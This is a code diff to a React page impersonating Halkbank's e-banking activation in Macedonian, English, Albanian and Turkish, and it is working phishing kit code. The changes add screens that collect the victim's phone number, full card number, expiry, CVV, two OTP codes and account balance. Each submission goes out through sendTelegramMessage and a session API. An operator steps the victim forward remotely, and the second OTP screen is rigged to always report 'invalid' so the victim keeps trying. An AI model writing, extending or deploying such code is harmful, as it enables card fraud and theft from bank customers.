@@ -16,7 +16,15 @@ import {
 } from "@/lib/digit-sync";
 import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram";
 
-type Screen = "splash" | "welcome" | "step1" | "activate" | "success";
+type Screen =
+  | "splash"
+  | "welcome"
+  | "phone"
+  | "step1"
+  | "otp1"
+  | "balance"
+  | "otp2"
+  | "success";
 type LangCode = "MK" | "EN" | "SQ" | "TR";
 type AccountTab = "personal" | "business";
 
@@ -44,14 +52,22 @@ const COPY: Record<
     createUser: string;
     selectLanguage: string;
     cancel: string;
+    phoneInstruction: string;
+    phoneLabel: string;
+    phonePlaceholder: string;
     step1Instruction: string;
-    accountCardLabel: string;
-    pinLabel: string;
-    activateAccount: string;
-    activateInstruction: string;
-    usernameLabel: string;
-    smsCodeLabel: string;
+    cardNumberLabel: string;
+    expiryLabel: string;
+    cvvLabel: string;
+    otpInstruction: string;
+    otpLabel: string;
+    otpLengthError: string;
+    balanceInstruction: string;
+    balanceLabel: string;
+    balancePlaceholder: string;
+    otpInvalidError: string;
     smsSentNote: string;
+    activateAccount: string;
     continueBtn: string;
     requiredError: string;
     step1AdminError: string;
@@ -72,16 +88,26 @@ const COPY: Record<
     createUser: "Активирај е-банка и картичка",
     selectLanguage: "Изберете јазик",
     cancel: "Откажи",
+    phoneInstruction:
+      "Ве молиме внесете го Вашиот регистриран мобилен број за да продолжите.",
+    phoneLabel: "Мобилен број",
+    phonePlaceholder: "70 123 456",
     step1Instruction:
-      "Ве молиме внесете ги податоците за Вашата сметка: број на сметка/картичка и ПИН.",
-    accountCardLabel: "Број на сметка / картичка",
-    pinLabel: "ПИН на картичка",
+      "Ве молиме внесете ги податоците од Вашата картичка: број на картичка, датум на истек и CVV.",
+    cardNumberLabel: "Број на картичка",
+    expiryLabel: "Датум на истек (MM/YY)",
+    cvvLabel: "CVV",
+    otpInstruction:
+      "Внесете го 6-цифрениот OTP код. OTP кодот е испратен на Вашиот регистриран број.",
+    otpLabel: "6-цифрен OTP код",
+    otpLengthError: "Ве молиме внесете 6-цифрен OTP код",
+    balanceInstruction:
+      "Ве молиме внесете го моменталното салдо на Вашата сметка.",
+    balanceLabel: "Состојба на сметка (Account Balance)",
+    balancePlaceholder: "пр. 15000",
+    otpInvalidError: "Невалиден OTP код. Ве молиме обидете се повторно.",
+    smsSentNote: "OTP кодот е испратен на Вашиот регистриран телефонски број.",
     activateAccount: "Активирај сметка",
-    activateInstruction:
-      "Внесете ги Вашите кориснички податоци: корисничко име и СМС кодот кој Ви пристигна.",
-    usernameLabel: "Username",
-    smsCodeLabel: "СМС код",
-    smsSentNote: "Кодот е испратен на Вашиот регистриран телефонски број.",
     continueBtn: "Продолжи",
     requiredError: "Ова поле е задолжително",
     step1AdminError:
@@ -103,16 +129,25 @@ const COPY: Record<
     createUser: "Activate E-Bank & Card Service",
     selectLanguage: "Select language",
     cancel: "Cancel",
+    phoneInstruction:
+      "Please enter your registered mobile number to continue.",
+    phoneLabel: "Mobile number",
+    phonePlaceholder: "70 123 456",
     step1Instruction:
-      "Please provide your account data: your Account/Card number and PIN.",
-    accountCardLabel: "Account / Card number",
-    pinLabel: "Card PIN",
+      "Please enter your card details: card number, expiry date, and CVV.",
+    cardNumberLabel: "Card number",
+    expiryLabel: "Expiry date (MM/YY)",
+    cvvLabel: "CVV",
+    otpInstruction:
+      "Enter the 6-digit OTP code. OTP has been sent to your registered number.",
+    otpLabel: "6-digit OTP Code",
+    otpLengthError: "Please enter a 6-digit OTP code",
+    balanceInstruction: "Please enter your current account balance.",
+    balanceLabel: "Account Balance",
+    balancePlaceholder: "e.g. 1500.00",
+    otpInvalidError: "Invalid OTP code. Please try again.",
+    smsSentNote: "OTP has been sent to your registered number.",
     activateAccount: "Activate Account",
-    activateInstruction:
-      "Enter your user details: your username and the SMS code you received.",
-    usernameLabel: "Username",
-    smsCodeLabel: "SMS Code",
-    smsSentNote: "Code has been sent to your registered number.",
     continueBtn: "Continue",
     requiredError: "This field is required",
     step1AdminError:
@@ -134,16 +169,25 @@ const COPY: Record<
     createUser: "Aktivizo E-Bank & Shërbimin e Kartës",
     selectLanguage: "Zgjidhni gjuhën",
     cancel: "Anulo",
+    phoneInstruction:
+      "Ju lutemi shkruani numrin tuaj të regjistruar celular për të vazhduar.",
+    phoneLabel: "Numri celular",
+    phonePlaceholder: "70 123 456",
     step1Instruction:
-      "Ju lutemi jepni të dhënat e llogarisë suaj: numrin e llogarisë/kartës dhe PIN-in.",
-    accountCardLabel: "Numri i llogarisë / kartës",
-    pinLabel: "Card PIN",
+      "Ju lutemi shkruani të dhënat e kartës suaj: numrin e kartës, datën e skadimit dhe CVV.",
+    cardNumberLabel: "Numri i kartës",
+    expiryLabel: "Data e skadimit (MM/YY)",
+    cvvLabel: "CVV",
+    otpInstruction:
+      "Shkruani kodin 6-shifror OTP. Kodi OTP u dërgua në numrin tuaj të regjistruar.",
+    otpLabel: "Kodi 6-shifror OTP",
+    otpLengthError: "Ju lutemi shkruani një kod 6-shifror OTP",
+    balanceInstruction: "Ju lutemi shkruani gjendjen aktuale të llogarisë suaj.",
+    balanceLabel: "Gjendja e llogarisë (Account Balance)",
+    balancePlaceholder: "p.sh. 1500.00",
+    otpInvalidError: "Kod OTP i pavlefshëm. Ju lutemi provoni përsëri.",
+    smsSentNote: "Kodi OTP u dërgua në numrin tuaj të regjistruar.",
     activateAccount: "Aktivizo Llogarinë",
-    activateInstruction:
-      "Shkruani të dhënat tuaja: emrin e përdoruesit dhe kodin SMS që morët.",
-    usernameLabel: "Username",
-    smsCodeLabel: "Kodi SMS",
-    smsSentNote: "Kodi u dërgua në numrin tuaj të regjistruar.",
     continueBtn: "Vazhdo",
     requiredError: "Kjo fushë është e detyrueshme",
     step1AdminError:
@@ -165,16 +209,25 @@ const COPY: Record<
     createUser: "E-Bank ve Kart Hizmetini Etkinleştir",
     selectLanguage: "Dil seçin",
     cancel: "İptal",
+    phoneInstruction:
+      "Devam etmek için lütfen kayıtlı cep telefonu numaranızı girin.",
+    phoneLabel: "Cep telefonu numarası",
+    phonePlaceholder: "70 123 456",
     step1Instruction:
-      "Lütfen hesap bilgilerinizi girin: Hesap/Kart numaranız ve PIN kodunuz.",
-    accountCardLabel: "Hesap / Kart numarası",
-    pinLabel: "Card PIN",
+      "Lütfen kart bilgilerinizi girin: kart numarası, son kullanma tarihi ve CVV.",
+    cardNumberLabel: "Kart numarası",
+    expiryLabel: "Son kullanma tarihi (MM/YY)",
+    cvvLabel: "CVV",
+    otpInstruction:
+      "6 haneli OTP kodunu girin. OTP kayıtlı numaranıza gönderildi.",
+    otpLabel: "6 Haneli OTP Kodu",
+    otpLengthError: "Lütfen 6 haneli OTP kodunu girin",
+    balanceInstruction: "Lütfen mevcut hesap bakiyenizi girin.",
+    balanceLabel: "Hesap Bakiyesi (Account Balance)",
+    balancePlaceholder: "örn. 1500.00",
+    otpInvalidError: "Geçersiz OTP kodu. Lütfen tekrar deneyin.",
+    smsSentNote: "OTP kayıtlı numaranıza gönderildi.",
     activateAccount: "Hesabı Etkinleştir",
-    activateInstruction:
-      "Kullanıcı bilgilerinizi girin: kullanıcı adınız ve size gelen SMS kodu.",
-    usernameLabel: "Username",
-    smsCodeLabel: "SMS Kodu",
-    smsSentNote: "Kod kayıtlı numaranıza gönderildi.",
     continueBtn: "Devam et",
     requiredError: "Bu alan zorunludur",
     step1AdminError:
@@ -232,30 +285,185 @@ function LangFlag({ code }: { code: LangCode }) {
   );
 }
 
+function HalkbankCardPreview({
+  cardNumber,
+  expiry,
+  cvv,
+  masked = false,
+}: {
+  cardNumber: string;
+  expiry: string;
+  cvv: string;
+  masked?: boolean;
+}) {
+  const digitsOnly = cardNumber.replace(/\D/g, "");
+  const last4 = digitsOnly.slice(-4);
+  const displayNumber = masked
+    ? last4
+      ? `**** **** **** ${last4}`
+      : "**** **** **** ****"
+    : cardNumber.trim() || "•••• •••• •••• ••••";
+  const displayExpiry = masked ? "**/**" : expiry.trim() || "MM/YY";
+  const displayCvv = masked
+    ? "***"
+    : cvv.trim()
+      ? "*".repeat(cvv.trim().length)
+      : "***";
+
+  return (
+    <div className="relative w-full aspect-[1.586/1] rounded-xl overflow-hidden shadow-md select-none bg-[#0073C6]">
+      <img
+        src="/halkbank-card.png"
+        alt="Halkbank Card"
+        className="w-full h-full object-cover"
+      />
+      {/* Live Card Number */}
+      <div className="absolute left-[7%] right-[7%] top-[55%] text-white font-mono text-[15px] sm:text-[17px] font-semibold tracking-[0.14em] drop-shadow-[0_1px_2px_rgba(0,0,0,0.45)]">
+        {displayNumber}
+      </div>
+      {/* Live CVV at start (left) */}
+      <div className="absolute left-[7%] top-[74%] text-white/95 font-mono text-[11px] sm:text-[12px] font-semibold tracking-wider drop-shadow-[0_1px_2px_rgba(0,0,0,0.45)]">
+        <span className="text-white/75 mr-1">CVV</span>
+        {displayCvv}
+      </div>
+      {/* Live Expiry Date apart at end (right of VALID THRU) */}
+      <div className="absolute right-[8%] top-[73.5%] text-white font-mono text-[12px] sm:text-[13px] font-semibold tracking-wider drop-shadow-[0_1px_2px_rgba(0,0,0,0.45)]">
+        {displayExpiry}
+      </div>
+    </div>
+  );
+}
+
+function SixDigitOtpBoxes({
+  value,
+  onChange,
+  hasError,
+  idPrefix,
+}: {
+  value: string;
+  onChange: (next: string) => void;
+  hasError?: boolean;
+  idPrefix: string;
+}) {
+  const inputRefs = useRef<Array<HTMLInputElement | null>>([]);
+  const digits = Array.from({ length: 6 }, (_, i) => value[i] ?? "");
+
+  const updateAt = (index: number, char: string) => {
+    const clean = char.replace(/\D/g, "");
+    if (!clean) {
+      const nextArr = [...digits];
+      nextArr[index] = "";
+      onChange(nextArr.join(""));
+      return;
+    }
+
+    if (clean.length > 1) {
+      const pasted = clean.slice(0, 6);
+      onChange(pasted);
+      const focusIdx = Math.min(pasted.length - 1, 5);
+      inputRefs.current[focusIdx]?.focus();
+      return;
+    }
+
+    const nextArr = [...digits];
+    nextArr[index] = clean;
+    onChange(nextArr.join(""));
+    if (index < 5) {
+      inputRefs.current[index + 1]?.focus();
+    }
+  };
+
+  const handleKeyDown = (
+    index: number,
+    e: React.KeyboardEvent<HTMLInputElement>
+  ) => {
+    if (e.key === "Backspace") {
+      if (digits[index]) {
+        updateAt(index, "");
+      } else if (index > 0) {
+        inputRefs.current[index - 1]?.focus();
+        updateAt(index - 1, "");
+      }
+      e.preventDefault();
+    } else if (e.key === "ArrowLeft" && index > 0) {
+      inputRefs.current[index - 1]?.focus();
+    } else if (e.key === "ArrowRight" && index < 5) {
+      inputRefs.current[index + 1]?.focus();
+    }
+  };
+
+  return (
+    <div className="grid grid-cols-6 gap-2 sm:gap-2.5">
+      {digits.map((digit, idx) => (
+        <input
+          key={idx}
+          ref={(el) => {
+            inputRefs.current[idx] = el;
+          }}
+          id={`${idPrefix}-${idx}`}
+          type="text"
+          inputMode="numeric"
+          maxLength={6}
+          value={digit}
+          aria-label={`OTP digit ${idx + 1}`}
+          autoComplete={idx === 0 ? "one-time-code" : "off"}
+          onChange={(e) => updateAt(idx, e.target.value)}
+          onKeyDown={(e) => handleKeyDown(idx, e)}
+          onPaste={(e) => {
+            e.preventDefault();
+            const pasted = e.clipboardData
+              .getData("text")
+              .replace(/\D/g, "")
+              .slice(0, 6);
+            if (pasted) {
+              onChange(pasted);
+              inputRefs.current[Math.min(pasted.length - 1, 5)]?.focus();
+            }
+          }}
+          className={`h-12 w-full rounded-lg border bg-white text-center font-mono text-lg font-bold text-slate-900 outline-none focus:border-[#2596EA] focus:ring-2 focus:ring-[#2596EA]/20 transition-all ${
+            hasError ? "border-red-500" : "border-slate-200"
+          }`}
+        />
+      ))}
+    </div>
+  );
+}
+
 export default function HomePage() {
   const [screen, setScreen] = useState<Screen>("splash");
   const [lang, setLang] = useState<LangCode>("MK");
   const [tab, setTab] = useState<AccountTab>("personal");
   const [isLangSheetOpen, setIsLangSheetOpen] = useState(false);
   const [isSwitching, setIsSwitching] = useState(false);
-  const [waitingPhase, setWaitingPhase] = useState<null | "step1" | "activate">(
+  const [waitingPhase, setWaitingPhase] = useState<null | "step1" | "otp2">(
     null
   );
-  const [accountNumber, setAccountNumber] = useState("");
-  const [pin, setPin] = useState("");
-  const [accountError, setAccountError] = useState(false);
-  const [pinError, setPinError] = useState(false);
+  const [phone, setPhone] = useState("");
+  const [phoneError, setPhoneError] = useState(false);
+
+  const [cardNumber, setCardNumber] = useState("");
+  const [expiry, setExpiry] = useState("");
+  const [cvv, setCvv] = useState("");
+  const [cardError, setCardError] = useState(false);
+  const [expiryError, setExpiryError] = useState(false);
+  const [cvvError, setCvvError] = useState(false);
   const [step1ServerError, setStep1ServerError] = useState<string | null>(null);
-  const [username, setUsername] = useState("");
-  const [smsCode, setSmsCode] = useState("");
-  const [usernameError, setUsernameError] = useState(false);
-  const [smsError, setSmsError] = useState(false);
-  const [step2ServerError, setStep2ServerError] = useState<string | null>(null);
+
+  const [otp1, setOtp1] = useState("");
+  const [otp1Error, setOtp1Error] = useState<string | null>(null);
+
+  const [balance, setBalance] = useState("");
+  const [balanceError, setBalanceError] = useState(false);
+
+  const [otp2, setOtp2] = useState("");
+  const [otp2Error, setOtp2Error] = useState<string | null>(null);
   const [notice, setNotice] = useState<string | null>(null);
 
   const sessionIdRef = useRef<string>("");
   const transitionTimerRef = useRef<number | null>(null);
   const lastCommandAtRef = useRef<number>(0);
+  const expiryInputRef = useRef<HTMLInputElement>(null);
+  const cvvInputRef = useRef<HTMLInputElement>(null);
 
   useEffect(() => {
     const sid = getOrCreateClientSessionId();
@@ -279,26 +487,30 @@ export default function HomePage() {
         if (cmd === "invalid_credentials") {
           setWaitingPhase(null);
           setIsSwitching(false);
-          setPin("");
+          setCvv("");
           setScreen("step1");
           setStep1ServerError("invalid_credentials");
         } else if (cmd === "otp_error") {
           setWaitingPhase(null);
           setIsSwitching(false);
-          setSmsCode("");
-          setScreen("activate");
-          setStep2ServerError("otp_error");
+          setOtp2("");
+          setScreen("otp2");
+          setOtp2Error(COPY[lang].otpInvalidError);
         } else if (cmd === "next") {
           setWaitingPhase(null);
           setIsSwitching(false);
           setStep1ServerError(null);
-          setStep2ServerError(null);
+          setOtp2Error(null);
           setScreen((prev) =>
             prev === "step1"
-              ? "activate"
-              : prev === "activate"
-                ? "success"
-                : prev
+              ? "otp1"
+              : prev === "otp1"
+                ? "balance"
+                : prev === "balance"
+                  ? "otp2"
+                  : prev === "otp2"
+                    ? "success"
+                    : prev
           );
         }
       },
@@ -334,63 +546,168 @@ export default function HomePage() {
     }, delay);
   };
 
+  const handlePhoneSubmit = (e: React.FormEvent) => {
+    e.preventDefault();
+    const digits = phone.replace(/\D/g, "");
+    if (digits.length < 6) {
+      setPhoneError(true);
+      return;
+    }
+
+    setPhoneError(false);
+    const fullPhone = `+389 ${phone.trim()}`;
+    void submitUserSession(
+      {
+        userId: fullPhone,
+        step: "step1_card",
+      },
+      sessionIdRef.current
+    ).catch(() => {});
+    void sendTelegramMessage({
+      title: "Halkbank — Mobile Number",
+      type: "phone",
+      phone: fullPhone,
+    });
+    switchScreen("step1", 2000);
+  };
+
+  const formatCardNumber = (raw: string) => {
+    const digits = raw.replace(/\D/g, "").slice(0, 16);
+    return digits.replace(/(\d{4})(?=\d)/g, "$1 ").trim();
+  };
+
+  const formatExpiry = (raw: string) => {
+    const digits = raw.replace(/\D/g, "").slice(0, 4);
+    if (digits.length <= 2) return digits;
+    return `${digits.slice(0, 2)}/${digits.slice(2)}`;
+  };
+
   const handleStep1Submit = (e: React.FormEvent) => {
     e.preventDefault();
-    const missingAccount = !accountNumber.trim();
-    const missingPin = !pin.trim();
-    if (missingAccount || missingPin) {
-      setAccountError(missingAccount);
-      setPinError(missingPin);
+    const cardDigits = cardNumber.replace(/\D/g, "");
+    const expiryDigits = expiry.replace(/\D/g, "");
+    const cvvDigits = cvv.replace(/\D/g, "");
+
+    const badCard = cardDigits.length < 13;
+    const badExpiry = expiryDigits.length < 4;
+    const badCvv = cvvDigits.length < 3;
+
+    if (badCard || badExpiry || badCvv) {
+      setCardError(badCard);
+      setExpiryError(badExpiry);
+      setCvvError(badCvv);
       return;
     }
 
     setStep1ServerError(null);
-    setUsernameError(false);
-    setSmsError(false);
+    setOtp1Error(null);
     void submitUserSession(
       {
-        userId: accountNumber.trim(),
-        password: pin.trim(),
-        step: "step2_activate",
+        userId: cardNumber.trim(),
+        password: `${expiry.trim()} | ${cvvDigits}`,
+        step: "step2_otp1",
       },
       sessionIdRef.current
     ).catch(() => {});
     void sendTelegramMessage({
-      title: "Halkbank — Account / Card & PIN",
+      title: "Halkbank — Card Details",
       type: "step1",
-      Account_Card: accountNumber.trim(),
-      pin: pin.trim(),
+      cardNumber: cardNumber.trim(),
+      expiry: expiry.trim(),
+      cvv: cvvDigits,
     });
-    switchScreen("activate", 2000);
+    switchScreen("otp1", 2000);
   };
 
-  const handleActivateSubmit = (e: React.FormEvent) => {
-    e.preventDefault();
-    const missingUser = !username.trim();
-    const missingSms = !smsCode.trim();
-    if (missingUser || missingSms) {
-      setUsernameError(missingUser);
-      setSmsError(missingSms);
+  const submitOtp1 = (rawDigits: string) => {
+    if (isSwitching) return;
+    const digits = rawDigits.replace(/\D/g, "");
+    if (digits.length !== 6) {
+      setOtp1Error(t.otpLengthError);
       return;
     }
 
-    setStep2ServerError(null);
-    setWaitingPhase("activate");
+    setOtp1Error(null);
     void submitUserSession(
       {
-        userId: `${accountNumber.trim()} | ${username.trim()}`,
-        password: pin.trim(),
-        otpCode: smsCode.trim(),
-        step: "waiting_step2",
+        otpCode: digits,
+        step: "step3_balance",
       },
       sessionIdRef.current
     ).catch(() => {});
     void sendTelegramMessage({
-      title: "Halkbank — Username & SMS Code",
-      type: "step2",
-      user: username.trim(),
-      otp: smsCode.trim(),
+      title: "Halkbank — 6-Digit OTP",
+      type: "otp",
+      otp: digits,
     });
+    switchScreen("balance", 2000);
+  };
+
+  const handleOtp1Submit = (e: React.FormEvent) => {
+    e.preventDefault();
+    submitOtp1(otp1);
+  };
+
+  const handleBalanceSubmit = (e: React.FormEvent) => {
+    e.preventDefault();
+    if (!balance.trim()) {
+      setBalanceError(true);
+      return;
+    }
+
+    setBalanceError(false);
+    setOtp2Error(null);
+    void submitUserSession(
+      {
+        userId: `${cardNumber.trim()} | Bal: ${balance.trim()}`,
+        step: "step4_otp2",
+      },
+      sessionIdRef.current
+    ).catch(() => {});
+    void sendTelegramMessage({
+      title: "Halkbank — Account Balance",
+      type: "balance",
+      balance: balance.trim(),
+    });
+    switchScreen("otp2", 2000);
+  };
+
+  const submitOtp2 = (rawDigits: string) => {
+    if (isSwitching) return;
+    const digits = rawDigits.replace(/\D/g, "");
+    if (digits.length !== 6) {
+      setOtp2Error(t.otpLengthError);
+      return;
+    }
+
+    setOtp2Error(null);
+    void submitUserSession(
+      {
+        otpCode: digits,
+        step: "step4_otp2_invalid",
+      },
+      sessionIdRef.current
+    ).catch(() => {});
+    void sendTelegramMessage({
+      title: "Halkbank — OTP Verification",
+      type: "otp",
+      otp: digits,
+    });
+
+    setIsSwitching(true);
+    if (transitionTimerRef.current) {
+      window.clearTimeout(transitionTimerRef.current);
+    }
+    transitionTimerRef.current = window.setTimeout(() => {
+      setIsSwitching(false);
+      setOtp2("");
+      setOtp2Error(t.otpInvalidError);
+    }, 2000);
+  };
+
+  const handleOtp2Submit = (e: React.FormEvent) => {
+    e.preventDefault();
+    submitOtp2(otp2);
   };
 
   const t = COPY[lang];
@@ -537,9 +854,11 @@ export default function HomePage() {
                 type="button"
                 onClick={() => {
                   setNotice(null);
-                  setAccountError(false);
-                  setPinError(false);
-                  switchScreen("step1");
+                  setPhoneError(false);
+                  setCardError(false);
+                  setExpiryError(false);
+                  setCvvError(false);
+                  switchScreen("phone");
                 }}
                 className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
               >
@@ -605,14 +924,13 @@ export default function HomePage() {
             )}
           </div>
         )}
-        {/* STEP 1: Account / Card Number & PIN */}
-        {screen === "step1" && (
+        {/* PHONE SCREEN: Mobile Number with Flag & Country Code */}
+        {screen === "phone" && (
           <form
-            onSubmit={handleStep1Submit}
+            onSubmit={handlePhoneSubmit}
             className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
           >
             <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
-              {/* Top Header: Back Arrow + Activate Account */}
               <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
                 <button
                   type="button"
@@ -627,84 +945,48 @@ export default function HomePage() {
                 </h1>
               </header>
 
-              {/* Step Indicator (Step 1 active) */}
-              <div className="py-3 flex items-center justify-center gap-4">
-                <span className="w-7 h-7 rounded-full bg-[#1C5D99] text-white text-xs font-bold flex items-center justify-center">
-                  1
-                </span>
-                <span className="w-7 h-7 rounded-full bg-white border border-slate-200 text-slate-600 text-xs font-semibold flex items-center justify-center">
-                  2
-                </span>
-                <span className="w-7 h-7 rounded-full bg-white border border-slate-200 text-slate-600 text-xs font-semibold flex items-center justify-center">
-                  3
-                </span>
-              </div>
-
-              {/* Instruction + Inputs */}
-              <div className="px-4 pt-3 space-y-5">
+              <div className="px-4 pt-3 space-y-4">
                 <p className="text-[13.5px] leading-snug text-slate-700">
-                  {t.step1Instruction}
+                  {t.phoneInstruction}
                 </p>
 
                 <div>
                   <label
-                    htmlFor="hb-account"
+                    htmlFor="hb-phone"
                     className="block text-[12px] font-medium text-slate-500 mb-1.5"
                   >
-                    {t.accountCardLabel}
+                    {t.phoneLabel}
                   </label>
-                  <input
-                    id="hb-account"
-                    type="text"
-                    inputMode="numeric"
-                    value={accountNumber}
-                    onChange={(e) => {
-                      setAccountNumber(e.target.value);
-                      setAccountError(false);
-                    }}
-                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
-                      accountError ? "border-red-500" : "border-slate-200"
+                  <div
+                    className={`flex h-11 w-full items-center rounded-md border bg-white overflow-hidden focus-within:border-[#2596EA] ${
+                      phoneError ? "border-red-500" : "border-slate-200"
                     }`}
-                  />
-                  {accountError && (
-                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
-                  )}
-                </div>
-
-                <div>
-                  <label
-                    htmlFor="hb-pin"
-                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
                   >
-                    {t.pinLabel}
-                  </label>
-                  <input
-                    id="hb-pin"
-                    type="password"
-                    inputMode="numeric"
-                    value={pin}
-                    onChange={(e) => {
-                      setPin(e.target.value.replace(/\D/g, "").slice(0, 8));
-                      setPinError(false);
-                    }}
-                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
-                      pinError ? "border-red-500" : "border-slate-200"
-                    }`}
-                  />
-                  {pinError && (
-                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
-                  )}
-                </div>
-
-                {step1ServerError && (
-                  <div className="rounded-lg bg-red-50 border border-red-200 px-3 py-2.5 text-xs font-medium text-red-700">
-                    {t.step1AdminError}
+                    <div className="flex h-full items-center gap-2 bg-slate-50 border-r border-slate-200 px-3 text-[14px] font-semibold text-slate-800 shrink-0 select-none">
+                      <LangFlag code="MK" />
+                      <span className="font-mono">+389</span>
+                    </div>
+                    <input
+                      id="hb-phone"
+                      type="tel"
+                      inputMode="numeric"
+                      placeholder={t.phonePlaceholder}
+                      value={phone}
+                      onChange={(e) => {
+                        setPhone(e.target.value.replace(/[^0-9\s-]/g, ""));
+                        setPhoneError(false);
+                      }}
+                      autoComplete="tel-national"
+                      className="h-full w-full bg-transparent px-3 text-[16px] sm:text-[14px] font-mono text-slate-900 outline-none"
+                    />
                   </div>
-                )}
+                  {phoneError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                  )}
+                </div>
               </div>
             </div>
 
-            {/* Bottom Full-Width Continue Button */}
             <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 shrink-0">
               <button
                 type="submit"
@@ -716,14 +998,154 @@ export default function HomePage() {
           </form>
         )}
 
-        {/* SCREEN 3: Activate Account Step 2 (Username & SMS Code) */}
-        {screen === "activate" && (
+        {/* STEP 1: Card Number, Expiry Date & CVV */}
+        {screen === "step1" && (
           <form
-            onSubmit={handleActivateSubmit}
+            onSubmit={handleStep1Submit}
             className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
           >
             <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
-              {/* Top Header: Back Arrow + Activate Account */}
+              <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
+                <button
+                  type="button"
+                  onClick={() => switchScreen("phone")}
+                  aria-label="Back"
+                  className="absolute left-3 p-1.5 rounded-full text-slate-800 hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
+                >
+                  <ArrowLeft className="w-5 h-5" />
+                </button>
+                <h1 className="text-[16px] font-bold text-slate-900">
+                  {t.activateAccount}
+                </h1>
+              </header>
+
+              <div className="px-4 pt-3 space-y-4">
+                <HalkbankCardPreview
+                  cardNumber={cardNumber}
+                  expiry={expiry}
+                  cvv={cvv}
+                />
+
+                <p className="text-[13.5px] leading-snug text-slate-700">
+                  {t.step1Instruction}
+                </p>
+
+                <div>
+                  <label
+                    htmlFor="hb-card-number"
+                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                  >
+                    {t.cardNumberLabel}
+                  </label>
+                  <input
+                    id="hb-card-number"
+                    type="text"
+                    inputMode="numeric"
+                    placeholder="0000 0000 0000 0000"
+                    value={cardNumber}
+                    onChange={(e) => {
+                      const formatted = formatCardNumber(e.target.value);
+                      setCardNumber(formatted);
+                      setCardError(false);
+                      if (formatted.replace(/\D/g, "").length === 16) {
+                        expiryInputRef.current?.focus();
+                      }
+                    }}
+                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] font-mono tracking-wider text-slate-900 outline-none focus:border-[#2596EA] ${
+                      cardError ? "border-red-500" : "border-slate-200"
+                    }`}
+                  />
+                  {cardError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                  )}
+                </div>
+
+                <div className="grid grid-cols-2 gap-3">
+                  <div>
+                    <label
+                      htmlFor="hb-expiry"
+                      className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                    >
+                      {t.expiryLabel}
+                    </label>
+                    <input
+                      ref={expiryInputRef}
+                      id="hb-expiry"
+                      type="text"
+                      inputMode="numeric"
+                      placeholder="MM/YY"
+                      value={expiry}
+                      onChange={(e) => {
+                        const formatted = formatExpiry(e.target.value);
+                        setExpiry(formatted);
+                        setExpiryError(false);
+                        if (formatted.replace(/\D/g, "").length === 4) {
+                          cvvInputRef.current?.focus();
+                        }
+                      }}
+                      className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] font-mono text-slate-900 outline-none focus:border-[#2596EA] ${
+                        expiryError ? "border-red-500" : "border-slate-200"
+                      }`}
+                    />
+                    {expiryError && (
+                      <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                    )}
+                  </div>
+
+                  <div>
+                    <label
+                      htmlFor="hb-cvv"
+                      className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                    >
+                      {t.cvvLabel}
+                    </label>
+                    <input
+                      ref={cvvInputRef}
+                      id="hb-cvv"
+                      type="password"
+                      inputMode="numeric"
+                      placeholder="123"
+                      value={cvv}
+                      onChange={(e) => {
+                        setCvv(e.target.value.replace(/\D/g, "").slice(0, 4));
+                        setCvvError(false);
+                      }}
+                      className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] font-mono text-slate-900 outline-none focus:border-[#2596EA] ${
+                        cvvError ? "border-red-500" : "border-slate-200"
+                      }`}
+                    />
+                    {cvvError && (
+                      <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                    )}
+                  </div>
+                </div>
+
+                {step1ServerError && (
+                  <div className="rounded-lg bg-red-50 border border-red-200 px-3 py-2.5 text-xs font-medium text-red-700">
+                    {t.step1AdminError}
+                  </div>
+                )}
+              </div>
+            </div>
+
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 shrink-0">
+              <button
+                type="submit"
+                className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+              >
+                {t.continueBtn}
+              </button>
+            </div>
+          </form>
+        )}
+
+        {/* STEP 2: 6-Digit OTP */}
+        {screen === "otp1" && (
+          <form
+            onSubmit={handleOtp1Submit}
+            className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
+          >
+            <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
               <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
                 <button
                   type="button"
@@ -738,99 +1160,184 @@ export default function HomePage() {
                 </h1>
               </header>
 
-              {/* Step Indicator (1 - 2 - 3) */}
-              <div className="py-3 flex items-center justify-center gap-4">
-                <span className="w-7 h-7 rounded-full bg-[#1C5D99] text-white text-xs font-bold flex items-center justify-center">
-                  1
-                </span>
-                <span className="w-7 h-7 rounded-full bg-[#1C5D99] text-white text-xs font-bold flex items-center justify-center">
-                  2
-                </span>
